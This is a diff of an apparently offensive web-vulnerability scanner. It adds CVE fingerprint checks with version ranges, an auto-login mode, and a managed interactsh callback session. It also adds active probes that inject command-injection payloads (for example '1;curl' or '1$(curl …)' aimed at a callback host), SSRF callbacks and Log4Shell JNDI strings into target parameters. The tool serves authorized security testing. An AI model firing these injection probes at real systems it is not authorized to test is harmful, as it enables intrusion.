@@ -105,6 +105,24 @@ New in v5.0 (manual-methods + WAF/403 bypass overhaul, 2026):
                                XSS, SQLi, SSTI) with ready one-liners (curl, ffuf,
                                sqlmap, dalfox, nuclei, wscat) and a red-team chaining
                                matrix — so you can drive the manual tries by hand.
+  ✦ --auto-manual             — EXECUTES that playbook instead of only printing it:
+                               the 403→bypass walk, reflection/CORS/open-redirect/
+                               SSTI and blind OOB probes are fanned out across the
+                               WHOLE discovered surface and auto-confirmed (blind
+                               hits via interactsh, dropped if silent). With your
+                               OWN test accounts (--auth-a/--auth-b) it also PROVES
+                               cross-account IDOR/BOLA (object listed under B, read
+                               by A), MFA/step-up skip (--auth-a-pre-mfa), and
+                               password-reset host injection (--reset-email, OOB).
+                               Included automatically by --full/--everything/--redteam.
+  ✦ auto-login                — so you never paste a token: give --creds-a user:pass
+                               (and --creds-b) + --login-url and the tool logs in,
+                               captures the session (cookie or token), VERIFIES it
+                               reads authenticated data, and only then runs the auth
+                               probes. --login-browser drives a real headless browser
+                               for SPA/JS logins (your Next.js target), and captures
+                               the pre-2FA session automatically iff an OTP field
+                               actually appears. A dead login is reported, never used.
   ✦ --tools                   — audits which offensive CLIs are installed (subfinder,
                                httpx, katana, gau, dalfox, nuclei, ffuf, sqlmap, gf,
                                dnsx, naabu, waybackurls, arjun) and prints install
@@ -253,7 +271,7 @@ Requirements:
   nuclei (optional):  go install github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest
 """
 
-import sys, ssl, json, socket, asyncio, datetime, subprocess, argparse, re, os, warnings, base64
+import sys, ssl, json, socket, asyncio, datetime, subprocess, argparse, re, os, warnings, base64, shutil, tempfile, atexit
 from urllib.parse import urljoin, urlparse, urlencode, parse_qs, urlunparse, quote, unquote
 from pathlib import Path
 from dataclasses import dataclass, field, asdict
@@ -300,7 +318,7 @@ except ImportError:
     HAS_PLAYWRIGHT = False
 
 # ── Constants ─────────────────────────────────────────────────────────────────
-VERSION  = "5.3.0"
+VERSION  = "5.10.0"
 TIMEOUT  = 12
 UA = "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36"
 BROWSER_HEADERS = {
@@ -649,115 +667,184 @@ SSRF_BYPASS_PAYLOADS = [
 ]
 
 # ── CVE fingerprint checks ────────────────────────────────────────────────────
+# ── Schema (v5.4) ─────────────────────────────────────────────────────────────
+# Each entry may carry:
+#   "ranges": version-verification policy consumed by version_in_range():
+#       None      → NOT a version-dependent CVE (an exposure / info finding). The
+#                   fingerprint alone is the finding; severity is kept as written.
+#       []        → version-dependent CVE whose exact vulnerable range is not
+#                   encoded here → NEVER auto-confirmed and NEVER auto-cleared;
+#                   always reported as a LOW "lead — verify the version".
+#       [ {op:bound}, ... ] → compared against the extracted running version.
+#                   ops: ge/gt/le/lt/eq. A version matches a dict if it satisfies
+#                   ALL ops in it; the list is OR (any dict matching = vulnerable).
+#   "kev":    static hint that the CVE is on the CISA KEV catalogue. The live KEV
+#             feed (fetch_kev_catalog) is authoritative and overrides this at runtime.
+#   "category": override for exposure-style entries (ranges None).
+# The verdict logic lives in check_cve_fingerprints(); see v5.4 VERSION-AWARE block.
 CVE_CHECKS = [
     {"cve":"CVE-2024-1709","product":"ConnectWise ScreenConnect","severity":"Critical",
      "paths":["/SetupWizard.aspx","/SetupWizard.aspx/"],
      "match":["SetupWizard","ScreenConnect","connectwise"],
-     "detail":"ConnectWise ScreenConnect SetupWizard endpoint exposed — CVE-2024-1709 (auth bypass, CVSS 10.0)",
+     "ranges":[{"lt":"23.9.8"}], "kev":True,
+     "detail":"ConnectWise ScreenConnect SetupWizard endpoint exposed — CVE-2024-1709 (auth bypass, CVSS 10.0), fixed in 23.9.8.",
      "remediation":"Upgrade ScreenConnect to 23.9.8+. Block /SetupWizard.aspx at edge."},
     {"cve":"CVE-2023-34362","product":"MOVEit Transfer","severity":"Critical",
      "paths":["/human.aspx","/api/v1/token","/moveit/","/MOVEitTransfer/"],
      "match":["MOVEit","Progress MOVEit","moveit.php"],
-     "detail":"MOVEit Transfer login page detected — CVE-2023-34362 (unauthenticated SQLi → RCE)",
+     "ranges":[], "kev":True,
+     "detail":"MOVEit Transfer login page detected — CVE-2023-34362 (unauthenticated SQLi → RCE). MOVEit build numbers are not read unauthenticated — confirm against the advisory.",
      "remediation":"Apply MOVEit security patches immediately. Restrict public access."},
     {"cve":"CVE-2023-4966","product":"Citrix NetScaler","severity":"Critical",
      "paths":["/oauth/idp/.well-known/openid-configuration","/nf/auth/doAuthentication.do"],
      "match":["citrix","netscaler","ns_af=","NSC_","csg_tunnel"],
-     "detail":"Citrix NetScaler detected — CVE-2023-4966 (Citrix Bleed, session token leak)",
+     "ranges":[], "kev":True,
+     "detail":"Citrix NetScaler detected — CVE-2023-4966 (Citrix Bleed, session-token leak). NetScaler build strings (e.g. 13.1-49.15) are not exposed unauthenticated — confirm the build.",
      "remediation":"Apply Citrix security bulletin CTX579459 patches immediately."},
     {"cve":"CVE-2023-51467","product":"Apache OFBiz","severity":"Critical",
      "paths":["/webtools/control/ProgramExport","/webtools/control/main"],
      "match":["OFBiz","Apache OFBiz","ofbiz"],
-     "detail":"Apache OFBiz detected — CVE-2023-51467 (auth bypass → RCE)",
+     "ranges":[{"lt":"18.12.11"}], "kev":False,
+     "detail":"Apache OFBiz detected — CVE-2023-51467 (auth bypass → RCE), fixed in 18.12.11.",
      "remediation":"Upgrade to Apache OFBiz 18.12.11+"},
-    {"cve":"N-Central 0-Day","product":"N-Central N-Able","severity":"Critical",
+    {"cve":"EXPOSED","product":"N-Central N-Able","severity":"High","category":"exposed-mgmt-endpoint",
      "paths":["/dms2/services/","/dms/services/ServerMMS2","/mms3/","/dms2/"],
-     "match":["ServerMMS","N-central","N-able","ncentral","nable"],
-     "detail":"N-Central N-Able MMS service endpoint exposed — multiple unauthenticated RCE 0-days",
+     "match":["ServerMMS","N-central","N-able","ncentral"],
+     "ranges":None,
+     "detail":"N-Central N-Able MMS service endpoint exposed to the internet — management surface that should never be public (history of unauthenticated RCE). This is an EXPOSURE finding, not a specific CVE claim.",
      "remediation":"Restrict MMS endpoints to internal/WARP only. Apply latest N-Central patches."},
-    {"cve":"IBM Novalink 0-Day","product":"IBM PowerVM Novalink","severity":"Critical",
-     "paths":["/api/v1/","/api/v1/lpars","/api/v1/info"],
-     "match":["novalink","PowerVM","IBM PowerVM","prsm"],
-     "detail":"IBM PowerVM Novalink REST API exposed — unauthenticated RCE 0-days known",
+    {"cve":"EXPOSED","product":"IBM PowerVM Novalink","severity":"Medium","category":"exposed-mgmt-endpoint",
+     "paths":["/pvm/","/powervm/","/novalink/"],
+     "match":["novalink","PowerVM","IBM PowerVM"],
+     "ranges":None,
+     "detail":"IBM PowerVM Novalink management surface exposed — should be restricted to the management VLAN. EXPOSURE finding, not a specific CVE claim.",
      "remediation":"Restrict Novalink REST API to management VLAN only."},
-    {"cve":"CVE-2018-14486","product":"DotNetNuke (DNN)","severity":"High",
+    {"cve":"EXPOSED","product":"DotNetNuke (DNN)","severity":"Low","category":"outdated-product",
      "paths":["/DesktopModules/","/Portals/"],
-     "match":["DotNetNuke","DNN Platform","DesktopModules","__dnnVariable"],
-     "detail":"DotNetNuke installation detected — multiple XSS/injection CVEs",
-     "remediation":"Upgrade DNN to latest version."},
-    {"cve":"INFO","product":"phpMyAdmin","severity":"High",
+     "match":["DotNetNuke","DNN Platform","__dnnVariable"],
+     "ranges":None,
+     "detail":"DotNetNuke installation detected — historically affected by multiple XSS/injection CVEs. EXPOSURE lead only; confirm the DNN version against advisories before claiming any specific CVE.",
+     "remediation":"Upgrade DNN to the latest version; review installed modules."},
+    {"cve":"INFO","product":"phpMyAdmin","severity":"High","category":"exposed-panel",
      "paths":["/phpmyadmin/","/pma/","/phpMyAdmin/"],
      "match":["phpMyAdmin","pma_username","PMA_VERSION"],
+     "ranges":None,
      "detail":"phpMyAdmin panel publicly accessible",
      "remediation":"Restrict phpMyAdmin to localhost or management IP. Use SSH tunnel."},
-    {"cve":"INFO","product":"Spring Boot Actuator","severity":"High",
+    {"cve":"INFO","product":"Spring Boot Actuator","severity":"High","category":"exposed-panel",
      "paths":["/actuator/env","/actuator/mappings","/actuator/beans"],
      "match":["spring","actuator","activeProfiles","classLoader"],
+     "ranges":None,
      "detail":"Spring Boot Actuator env endpoint exposed — discloses environment variables",
      "remediation":"Disable Actuator in production or restrict to management port."},
     {"cve":"CVE-2023-38826","product":"Follett Destiny","severity":"Critical",
      "paths":["/common/","/destiny/","/logon.jsp"],
      "match":["Destiny","Follett","Library Manager","destiny/logon"],
-     "detail":"Follett Destiny Library Manager detected — CVE-2023-38826/38827 (unauthenticated RCE)",
+     "ranges":[], "kev":False,
+     "detail":"Follett Destiny Library Manager detected — CVE-2023-38826/38827 (unauthenticated RCE). Confirm the Destiny version against the advisory.",
      "remediation":"Apply Follett security patches immediately."},
-    {"cve":"WordPress User Enum","product":"WordPress","severity":"Medium",
+    {"cve":"WordPress User Enum","product":"WordPress","severity":"Medium","category":"user-enumeration",
      "paths":["/wp-json/wp/v2/users","/wp-json/wp/v2/users?per_page=10"],
      "match":['"slug"','"link"','"avatar_urls"','"_links"'],
+     "ranges":None,
      "detail":"WordPress REST API leaks user accounts — user enumeration possible",
      "remediation":"Disable user endpoint: add_filter('rest_endpoints', ...) or use plugin."},
-    # ── v5.2: recent high-impact pre-auth products (fingerprint → version-dependent CVE) ──
-    # These detect the PRODUCT; confirm the exact version is in the vulnerable range
-    # (advisory / CISA KEV) before claiming the CVE.
+    # ── recent high-impact pre-auth products (fingerprint → version-verified CVE) ──
+    # ranges are the authoritative vulnerable spans; where a product does not expose
+    # its version unauthenticated the verdict falls back to a LOW lead automatically.
     {"cve":"CVE-2023-7028","product":"GitLab","severity":"Critical",
      "paths":["/users/sign_in","/users/password/new"],
      "match":["GitLab","gon.","_gitlab_session"],
-     "detail":"GitLab detected — CVE-2023-7028 (account takeover via password-reset email to attacker address, 16.1–16.7).",
+     "ranges":[{"ge":"16.1","lt":"16.1.6"},{"ge":"16.2","lt":"16.2.9"},{"ge":"16.3","lt":"16.3.7"},
+               {"ge":"16.4","lt":"16.4.5"},{"ge":"16.5","lt":"16.5.6"},{"ge":"16.6","lt":"16.6.4"},
+               {"ge":"16.7","lt":"16.7.2"}], "kev":True,
+     "detail":"GitLab detected — CVE-2023-7028 (account takeover via password-reset email to attacker address). Affects 16.1–16.7 before the fixed point releases.",
      "remediation":"Upgrade GitLab to 16.7.2/16.6.4/16.5.6+; require MFA; audit reset logs."},
     {"cve":"CVE-2024-23897","product":"Jenkins","severity":"Critical",
      "paths":["/login","/","/cli"],
      "match":["Jenkins","X-Jenkins","jenkins-session","hudson"],
-     "detail":"Jenkins detected — CVE-2024-23897 (CLI arbitrary file read, pre-auth → secrets → RCE) for ≤2.441 / LTS ≤2.426.2.",
+     "ranges":[{"lt":"2.442"}], "kev":False,
+     "detail":"Jenkins detected — CVE-2024-23897 (CLI arbitrary file read, pre-auth → secrets → RCE) for ≤2.441 / LTS ≤2.426.2. Version is read from the X-Jenkins response header.",
      "remediation":"Upgrade Jenkins to 2.442 / LTS 2.426.3+; disable CLI; restrict anonymous read."},
     {"cve":"CVE-2023-22515","product":"Atlassian Confluence","severity":"Critical",
      "paths":["/login.action","/setup/setupadministrator.action","/server-info.action"],
      "match":["Confluence","Atlassian","confluence-base-url","com.atlassian"],
-     "detail":"Confluence detected — CVE-2023-22515/22518 (broken access control → admin creation; improper authz → data wipe/RCE).",
+     "ranges":[{"ge":"8.0.0","lt":"8.3.3"},{"ge":"8.4.0","lt":"8.4.3"},{"ge":"8.5.0","lt":"8.5.2"}], "kev":True,
+     "detail":"Confluence detected — CVE-2023-22515 (broken access control → admin creation). Affects Data Center/Server 8.0.0–8.5.1.",
      "remediation":"Upgrade to a fixed Confluence Data Center/Server release; block /setup/* at the edge."},
     {"cve":"CVE-2024-21887","product":"Ivanti Connect Secure","severity":"Critical",
      "paths":["/dana-na/auth/url_default/welcome.cgi","/dana-na/","/api/v1/configuration"],
      "match":["Pulse Secure","Ivanti","dana-na","Connect Secure","welcome.cgi"],
-     "detail":"Ivanti/Pulse Connect Secure detected — CVE-2023-46805 + CVE-2024-21887 (auth-bypass + command injection → pre-auth RCE); also CVE-2025-22457.",
+     "ranges":[], "kev":True,
+     "detail":"Ivanti/Pulse Connect Secure detected — CVE-2023-46805 + CVE-2024-21887 (auth-bypass + command injection → pre-auth RCE); also CVE-2025-22457. Confirm the ICS version.",
      "remediation":"Apply Ivanti patches + run the Integrity Checker Tool; rotate all secrets after exposure."},
     {"cve":"CVE-2024-55591","product":"Fortinet FortiOS SSL-VPN","severity":"Critical",
      "paths":["/remote/login","/remote/fgt_lang","/login"],
      "match":["fortigate","forticlient","fortinet","/remote/login"],
-     "detail":"Fortinet FortiOS/FortiGate SSL-VPN detected — CVE-2024-55591 (websocket auth bypass → super-admin); also FortiWeb CVE-2025-25257.",
+     "ranges":[], "kev":True,
+     "detail":"Fortinet FortiOS/FortiGate SSL-VPN detected — CVE-2024-55591 (websocket auth bypass → super-admin); also FortiWeb CVE-2025-25257. Confirm the FortiOS build.",
      "remediation":"Upgrade FortiOS per FG-IR advisory; restrict mgmt interface; disable SSL-VPN if unused."},
     {"cve":"CVE-2023-27350","product":"PaperCut MF/NG","severity":"Critical",
      "paths":["/app","/app?service=page/SetupCompleted","/admin"],
      "match":["PaperCut","papercut","SetupCompleted"],
-     "detail":"PaperCut MF/NG detected — CVE-2023-27350 (auth bypass → RCE via scripting) for <20.1.7/21.2.11/22.0.9.",
+     "ranges":[{"lt":"20.1.7"},{"ge":"21.0","lt":"21.2.11"},{"ge":"22.0","lt":"22.0.9"}], "kev":True,
+     "detail":"PaperCut MF/NG detected — CVE-2023-27350 (auth bypass → RCE via scripting) for <20.1.7 / <21.2.11 / <22.0.9.",
      "remediation":"Upgrade PaperCut; restrict admin to internal; block external /app."},
     {"cve":"CVE-2023-26360","product":"Adobe ColdFusion","severity":"Critical",
      "paths":["/CFIDE/administrator/","/CFIDE/adminapi/","/cf_scripts/scripts/ajax/"],
      "match":["ColdFusion","CFIDE","Adobe ColdFusion"],
-     "detail":"Adobe ColdFusion detected — CVE-2023-26360 (improper access control → arbitrary file read / RCE, pre-auth).",
+     "ranges":[], "kev":True,
+     "detail":"Adobe ColdFusion detected — CVE-2023-26360 (improper access control → arbitrary file read / RCE, pre-auth). Confirm the ColdFusion update level.",
      "remediation":"Apply ColdFusion update; block /CFIDE/administrator externally."},
     {"cve":"CVE-2025-23006","product":"SonicWall SMA 1000","severity":"Critical",
      "paths":["/","/cgi-bin/welcome","/__api__/v1/logon"],
      "match":["SonicWall","Virtual Office","sma1000","Appliance Management Console"],
+     "ranges":[], "kev":True,
      "detail":"SonicWall SMA1000 detected — CVE-2025-23006 (pre-auth deserialization → RCE). Confirm firmware version.",
      "remediation":"Apply SonicWall patch; restrict AMC/management interfaces to trusted networks."},
     {"cve":"CVE-2021-43798","product":"Grafana","severity":"High",
      "paths":["/login","/api/health"],
      "match":["Grafana","grafana_session","grafanaBootData"],
-     "detail":"Grafana detected — CVE-2021-43798 (plugin path traversal → arbitrary file read) for 8.0.0–8.3.0; also check anon-access misconfig.",
+     "ranges":[{"ge":"8.0.0","le":"8.3.0"}], "kev":True,
+     "detail":"Grafana detected — CVE-2021-43798 (plugin path traversal → arbitrary file read) for 8.0.0–8.3.0. Version is read from /api/health.",
      "remediation":"Upgrade Grafana ≥8.3.1; disable anonymous org access; restrict /public/plugins."},
     {"cve":"CVE-2025-20337","product":"Cisco ISE","severity":"Critical",
      "paths":["/admin/login.jsp","/admin/"],
      "match":["Identity Services Engine","Cisco ISE","ciscoise"],
+     "ranges":[], "kev":False,
      "detail":"Cisco Identity Services Engine detected — CVE-2025-20337 (pre-auth RCE as root). Confirm version against advisory.",
      "remediation":"Apply Cisco ISE patch; restrict admin portal to management network."},
+    # ── v5.4: additional vetted KEV-listed pre-auth products ──
+    {"cve":"CVE-2024-3400","product":"Palo Alto GlobalProtect","severity":"Critical",
+     "paths":["/global-protect/login.esp","/ssl-vpn/hipreport.esp","/global-protect/portal/css/login.css"],
+     "match":["GlobalProtect","global-protect","PanGPA","SSL-VPN Portal"],
+     "ranges":[], "kev":True,
+     "detail":"Palo Alto GlobalProtect portal detected — CVE-2024-3400 (unauthenticated OS command injection in PAN-OS with GlobalProtect + telemetry). Confirm the PAN-OS maintenance release.",
+     "remediation":"Apply the PAN-OS hotfix; disable device telemetry if unpatched; rotate credentials/keys."},
+    {"cve":"CVE-2023-20198","product":"Cisco IOS XE Web UI","severity":"Critical",
+     "paths":["/webui/logoutconfirm.html?logon_hash=1","/webui/"],
+     "match":["ios xe","cisco ios xe","webui_wsma"],
+     "ranges":[], "kev":True,
+     "detail":"Cisco IOS XE Web UI exposed — CVE-2023-20198 (privilege escalation → full admin, mass-exploited). The Web UI should never face the internet.",
+     "remediation":"Disable the HTTP/HTTPS server (no ip http server / secure-server); restrict to mgmt."},
+    {"cve":"CVE-2023-49103","product":"ownCloud graphapi","severity":"High",
+     "paths":["/apps/graphapi/vendor/microsoft/microsoft-graph/tests/GetPhpInfo.php","/owncloud/"],
+     "match":["ownCloud","owncloud","graphapi"],
+     "ranges":[], "kev":True,
+     "detail":"ownCloud detected — CVE-2023-49103 (graphapi app leaks PHP env incl. admin password/secrets via phpinfo). Confirm the graphapi app version.",
+     "remediation":"Update the graphapi app; delete GetPhpInfo.php; rotate ownCloud secrets & keys."},
+    {"cve":"CVE-2024-0204","product":"Fortra GoAnywhere MFT","severity":"Critical",
+     "paths":["/goanywhere/auth/Login.xhtml","/goanywhere/","/goanywhere/images/favicon.ico"],
+     "match":["GoAnywhere","goanywhere"],
+     "ranges":[{"lt":"7.4.1"}], "kev":True,
+     "detail":"Fortra GoAnywhere MFT detected — CVE-2024-0204 (authentication bypass → admin account creation) before 7.4.1.",
+     "remediation":"Upgrade GoAnywhere MFT to 7.4.1+; restrict the admin console."},
+    {"cve":"CVE-2023-34048","product":"VMware vCenter","severity":"Critical",
+     "paths":["/ui/","/websso/","/sdk"],
+     "match":["vSphere","vCenter","VMware"],
+     "ranges":[], "kev":True,
+     "detail":"VMware vCenter detected — CVE-2023-34048 (DCERPC out-of-bounds write → RCE). Confirm the vCenter build; the DCERPC vector is not HTTP-testable from here.",
+     "remediation":"Apply the vCenter security patch; restrict management network access."},
 ]
 
 SEV_ORDER = {"Critical":0,"High":1,"Medium":2,"Low":3,"Info":4}
@@ -1155,10 +1242,29 @@ def detect_ssrf_params(base_url: str, ssrf_callback: str = "") -> list:
                 "remediation": "Validate and allowlist URLs; block access to RFC1918 / 169.254.x.x ranges",
             })
 
-        # Active OOB probe (only if callback provided AND active mode enabled).
-        # NOTE: dispatching a probe is NOT a finding — it is only evidence once
-        # your out-of-band listener records a hit. Reported as Info, never High.
-        if ssrf_callback and HTTP_CFG["active"]:
+        # Active OOB probe (only if a callback/session exists AND active mode on).
+        # Managed session: one marker PER param, each tagged for end-of-scan
+        # correlation — confirmed if it fires, dropped otherwise (no listener to
+        # watch by hand). Legacy static string: single "dispatched" Info lead.
+        sess = OOB_SESSION
+        if sess is not None and sess.started and HTTP_CFG["active"]:
+            for param in list(dict.fromkeys(SSRF_PARAMS))[:12]:
+                cb, marker = sess.payload("ssrf", {"module": "ssrf", "url": base_url, "param": param})
+                probe_url = f"{base_url}{'&' if '?' in base_url else '?'}{param}={cb}"
+                try:
+                    http_get(probe_url, timeout=5, follow=False)
+                except Exception:
+                    continue
+                findings.append({
+                    "severity": "Info", "category": "ssrf",
+                    "title": f"SSRF OOB probe SENT on '{param}' — awaiting correlation",
+                    "url": probe_url,
+                    "_oob_marker": marker, "_oob_class": "SSRF",
+                    "evidence": f"Injected a managed interactsh callback into '{param}'.",
+                    "command": f'curl -s "{probe_url}"',
+                    "remediation": "Restrict server-side fetching; block RFC1918 / 169.254.0.0/16.",
+                })
+        elif ssrf_callback and HTTP_CFG["active"]:
             probed = []
             for param in list(dict.fromkeys(SSRF_PARAMS))[:12]:
                 probe_url = f"{base_url}{'&' if '?' in base_url else '?'}{param}={ssrf_callback}"
@@ -1692,6 +1798,128 @@ def _rand_marker(prefix: str = "bb") -> str:
     return prefix + "".join(random.choices(string.ascii_lowercase + string.digits, k=8))
 
 
+# ══════════════════════════════════════════════════════════════════════════════
+# Managed OOB (interactsh) session — closes the blind-injection loop.
+#
+# Before: the tool injected a user-pasted callback string and told the human to
+# "watch your listener", emitting Info/UNCONFIRMED noise either way (which is how
+# the YOURID.oast.pro placeholder ended up injected and never landing).
+#
+# Now: when --active is on and interactsh-client is installed but the user gave
+# no explicit --ssrf-callback, we spawn a managed interactsh session, capture its
+# OOB domain, mint a UNIQUE marker subdomain per injection point, and at scan end
+# poll the interaction stream. Any marker that received a DNS/HTTP interaction is
+# auto-promoted to a CONFIRMED High/Critical finding bound to its exact
+# URL+parameter; probes that never fired are dropped instead of reported.
+#
+# Correlation is a case-insensitive substring match of the (lowercase) marker
+# against the raw interaction JSON. This is deliberate: interactsh DNS records
+# come back with randomised 0x20 case (bBssrFABCD1234), so field-parsing is
+# fragile — but our markers are unique random tokens, so "did this token appear
+# anywhere in the interactions" is both robust and version-independent.
+# ══════════════════════════════════════════════════════════════════════════════
+class OOBSession:
+    def __init__(self):
+        self.proc = None
+        self.domain = ""           # generated OOB root, e.g. abcd….oast.site
+        self.int_file = ""         # interactsh JSONL interaction log
+        self.markers = {}          # marker -> context {module,url,param,class}
+        self.started = False
+        self._tmp = ""
+
+    def start(self, timeout: int = 30) -> bool:
+        cli = tool_path("interactsh-client")
+        if not cli:
+            return False
+        self._tmp = tempfile.mkdtemp(prefix="bb_oob_")
+        self.int_file = os.path.join(self._tmp, "interactions.jsonl")
+        pay_file = os.path.join(self._tmp, "payload.txt")
+        try:
+            self.proc = subprocess.Popen(
+                [cli, "-json", "-o", self.int_file, "-ps", "-psf", pay_file,
+                 "-duc", "-pi", "5", "-nf"],
+                stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        except Exception:
+            return False
+        deadline = time.time() + timeout
+        while time.time() < deadline:
+            if self.proc.poll() is not None:
+                return False
+            try:
+                if os.path.getsize(pay_file) > 0:
+                    dom = open(pay_file, encoding="utf-8", errors="replace").read().strip().splitlines()
+                    dom = dom[0].strip() if dom else ""
+                    if "." in dom:
+                        self.domain = dom
+                        self.started = True
+                        atexit.register(self.stop)   # never leak the client if the scan aborts
+                        return True
+            except OSError:
+                pass
+            time.sleep(0.5)
+        self.stop()
+        return False
+
+    def payload(self, prefix: str, ctx: dict):
+        """Mint a unique callback URL bound to one injection point.
+        Returns (callback_url, marker). Marker is a subdomain label so a blind
+        DNS lookup alone is enough to confirm."""
+        marker = _rand_marker(prefix)
+        self.markers[marker] = ctx or {}
+        return (f"http://{marker}.{self.domain}", marker)
+
+    def poll_hits(self, grace: int = 8) -> dict:
+        """Return {marker: {protocol, remote}} for markers that got interactions."""
+        if not self.started:
+            return {}
+        time.sleep(max(0, grace))          # let late async interactions land
+        try:
+            data = open(self.int_file, encoding="utf-8", errors="replace").read()
+        except Exception:
+            return {}
+        low = data.lower()
+        lines = data.splitlines()
+        hits = {}
+        for marker in self.markers:
+            mlow = marker.lower()
+            if mlow not in low:
+                continue
+            proto, remote = "dns/http", ""
+            for ln in lines:
+                if mlow in ln.lower():
+                    try:
+                        obj = json.loads(ln)
+                        proto = obj.get("protocol", proto) or proto
+                        remote = obj.get("remote-address", "") or remote
+                    except Exception:
+                        pass
+                    break
+            hits[marker] = {"protocol": proto, "remote": remote}
+        return hits
+
+    def stop(self):
+        if self.proc and self.proc.poll() is None:
+            try:
+                self.proc.terminate()
+                try:
+                    self.proc.wait(timeout=5)
+                except Exception:
+                    self.proc.kill()
+            except Exception:
+                pass
+        try:
+            if self._tmp and os.path.isdir(self._tmp):
+                shutil.rmtree(self._tmp, ignore_errors=True)
+        except Exception:
+            pass
+
+
+# Module-global managed session (set in main() when conditions are met). The
+# deep-injection probes consult it to mint correlated callbacks; None means fall
+# back to the legacy static --ssrf-callback string behaviour.
+OOB_SESSION: Optional["OOBSession"] = None
+
+
 def _set_param(url: str, param: str, value: str) -> str:
     """Return `url` with query `param` set to `value` (added if absent)."""
     from urllib.parse import urlsplit, urlunsplit, parse_qsl, urlencode
@@ -1844,7 +2072,7 @@ def deep_sqli_param(url: str, param: str, base_status: int, base_len: int,
 
 
 def deep_cmdi_param(url: str, param: str, oob: str, active: bool) -> Optional[dict]:
-    """Command injection: OOB (if callback) + time-based. Active only."""
+    """Command injection: time-based (local confirm) + OOB callback. Active only."""
     if not active:
         return None
     baseline_url = _set_param(url, param, "1")
@@ -1858,6 +2086,30 @@ def deep_cmdi_param(url: str, param: str, oob: str, active: bool) -> Optional[di
                               "user input. Confirm with an OOB callback before reporting.",
                     "command": f'curl -s "{probe.replace("sleep 5","id")}"   # swap sleep→id, then OOB-confirm',
                     "remediation": "Never pass user input to a shell; use exec-array APIs with a fixed binary + args."}
+    # OOB command injection — managed session only (so it can auto-confirm/drop).
+    # Fire several shell-separator shapes at ONE marker host; a DNS/HTTP hit on it
+    # proves blind RCE regardless of which separator the target shell honoured.
+    sess = OOB_SESSION
+    if oob and sess is not None and sess.started:
+        cb, marker = sess.payload("cmdi", {"module": "rce", "url": url, "param": param})
+        host = cb.split("://", 1)[-1]
+        shapes = [f"1;curl {cb}", f"1|curl {cb}", f"1`curl {cb}`", f"1$(curl {cb})",
+                  f"1&&curl {cb}", f"1;nslookup {host}", f"1&nslookup {host}&",
+                  f"1%0acurl {cb}"]
+        for val in shapes:
+            try:
+                http_get(_set_param(url, param, val), timeout=8)
+            except Exception:
+                pass
+        return {"severity": "Info", "category": "rce",
+                "title": f"Blind RCE (cmdi) probe SENT on '{param}' — awaiting OOB correlation",
+                "url": _set_param(url, param, shapes[0]),
+                "_oob_marker": marker, "_oob_class": "RCE (command injection)",
+                "detail": f"Injected OOB command-execution payloads into '{param}'. If the target shell "
+                          "runs them it will resolve/fetch our managed callback and the scan auto-confirms "
+                          "this as Critical at the end; no interaction = dropped.",
+                "command": f'curl -s "{_set_param(url, param, shapes[0])}"',
+                "remediation": "Never pass user input to a shell; use exec-array APIs with a fixed binary + args."}
     return None
 
 
@@ -1949,24 +2201,163 @@ def deep_crlf_param(url: str, param: str) -> Optional[dict]:
 
 
 def deep_ssrf_param(url: str, param: str, oob: str, active: bool) -> Optional[dict]:
-    """SSRF — OOB callback (active) else flag metadata-reachable param as a lead."""
-    if active and oob:
-        marker = _rand_marker("ssrf")
-        cb = oob.rstrip("/") + "/" + marker
-        if not cb.startswith("http"):
-            cb = "http://" + cb
+    """SSRF — OOB callback (active) else flag metadata-reachable param as a lead.
+
+    With a managed interactsh session (OOB_SESSION) the injected probe carries a
+    unique marker subdomain; the end-of-scan poll auto-promotes it to CONFIRMED
+    if the callback fires and drops it otherwise (see the _oob_marker handling in
+    main()). Without a managed session we fall back to the legacy static-string
+    callback the user passed via --ssrf-callback."""
+    if not (active and oob):
+        return None
+    sess = OOB_SESSION
+    if sess is not None and sess.started:
+        cb, marker = sess.payload("ssrf", {"module": "ssrf", "url": url, "param": param})
+        target = _set_param(url, param, cb)
         try:
-            http_get(_set_param(url, param, cb), timeout=10)
+            http_get(target, timeout=10)
         except Exception:
             pass
-        return {"severity": "High", "category": "ssrf",
-                "title": f"SSRF probe dispatched on '{param}' — check OOB listener",
-                "url": _set_param(url, param, cb),
-                "detail": f"Injected OOB callback into '{param}'. A hit on {oob} for token {marker} "
-                          "CONFIRMS SSRF; no hit = not confirmed (not a finding on its own).",
-                "command": f'curl -s "{_set_param(url, param, cb)}"   # watch interactsh/Collaborator for {marker}',
+        return {"severity": "Info", "category": "ssrf",
+                "title": f"SSRF probe SENT on '{param}' — awaiting OOB correlation",
+                "url": target,
+                "_oob_marker": marker, "_oob_class": "SSRF",
+                "detail": f"Injected a managed interactsh callback into '{param}'. If the target fetches "
+                          "it the scan auto-confirms this at the end; if nothing fires it is dropped.",
+                "command": f'curl -s "{target}"',
                 "remediation": "Allowlist outbound hosts; block RFC1918 + 169.254.169.254; disable unused URL schemes."}
-    return None
+    # legacy: user-supplied static --ssrf-callback (marker in the path)
+    marker = _rand_marker("ssrf")
+    cb = oob.rstrip("/") + "/" + marker
+    if not cb.startswith("http"):
+        cb = "http://" + cb
+    try:
+        http_get(_set_param(url, param, cb), timeout=10)
+    except Exception:
+        pass
+    return {"severity": "Info", "category": "ssrf",
+            "title": f"SSRF probe SENT on '{param}' — UNCONFIRMED, verify OOB listener",
+            "url": _set_param(url, param, cb),
+            "detail": f"Injected OOB callback into '{param}'. This only records that a probe was "
+                      f"SENT — it is NOT a finding. A hit on {oob} for token {marker} CONFIRMS "
+                      "SSRF and should then be raised as High by hand; no hit = nothing here.",
+            "command": f'curl -s "{_set_param(url, param, cb)}"   # watch interactsh/Collaborator for {marker}',
+            "remediation": "Allowlist outbound hosts; block RFC1918 + 169.254.169.254; disable unused URL schemes."}
+
+
+# Headers commonly logged verbatim by back-ends (where Log4j lookups fire).
+LOG4SHELL_HEADERS = ["User-Agent", "Referer", "X-Api-Version", "X-Forwarded-For",
+                     "X-Forwarded-Host", "X-Client-IP", "True-Client-IP", "Originating-IP",
+                     "X-Requested-With", "Authorization"]
+
+
+def deep_log4shell_param(url: str, param: str, oob: str, active: bool) -> Optional[dict]:
+    """Blind Log4Shell (CVE-2021-44228) — inject ${jndi:…} into the param and the
+    commonly-logged headers; a managed-OOB callback proves a vulnerable Log4j is
+    resolving the lookup → RCE. Managed session only (so it self-confirms/drops)."""
+    if not (active and oob):
